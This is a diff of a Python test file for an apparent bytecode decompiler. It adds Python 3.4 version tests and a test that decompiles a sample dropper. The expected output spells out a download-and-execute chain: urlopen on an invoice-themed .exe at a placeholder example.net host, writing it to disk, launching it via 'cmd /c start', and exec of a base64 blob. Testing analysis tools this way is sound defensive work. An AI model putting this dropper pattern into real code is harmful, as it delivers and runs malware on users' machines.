@@ -71,8 +71,24 @@ def test_python27_sample_rebuilt() -> None:
 
 def test_header_sizes_and_magic() -> None:
     assert d.version_for_magic(62211) == "2.7" and d.version_for_magic(3379) == "3.6"
-    assert d.version_for_magic(3394) == "3.7" and d.version_for_magic(3310) is None    # 3.4: not covered
-    assert (d.header_size("2.7"), d.header_size("3.6"), d.header_size("3.7")) == (8, 12, 16)
+    assert d.version_for_magic(3394) == "3.7" and d.version_for_magic(3310) == "3.4"
+    assert d.version_for_magic(3131) == "3.0" and d.version_for_magic(3180) == "3.2"
+    assert d.version_for_magic(3230) == "3.3" and d.version_for_magic(3351) == "3.5"
+    assert d.version_for_magic(3151) is None                                          # 3.1: no table
+    assert (d.header_size("2.7"), d.header_size("3.2"), d.header_size("3.3"), d.header_size("3.6"),
+            d.header_size("3.7")) == (8, 8, 12, 12, 16)
+
+
+def test_python34_sample_rebuilt() -> None:
+    r = d.decompile(_ms().pyc34_dropper())
+    assert r["version"] == "3.4" and not r["error"]
+    src = r["source"]
+    for want in ("import urllib.request as ur", "data = ur.urlopen(URL, timeout=10).read()",
+                 "with open(path, 'wb') as f:", "class Loader:", "def run(self, p):",
+                 "Popen(['cmd', '/c', 'start', p], stdout=PIPE, shell=True)",
+                 "exec(base64.b64decode('cHJpbnQoJ2luZXJ0IERvY3VUcmFjZVggc2FtcGxlJyk='))"):
+        assert want in src, want
+    assert "http://cdn-update.example.net/invoice/factura-2026-0187.exe" in r["strings"]
 
 
 def test_current_interpreter_matches_marshal(tmp_path: Path) -> None:
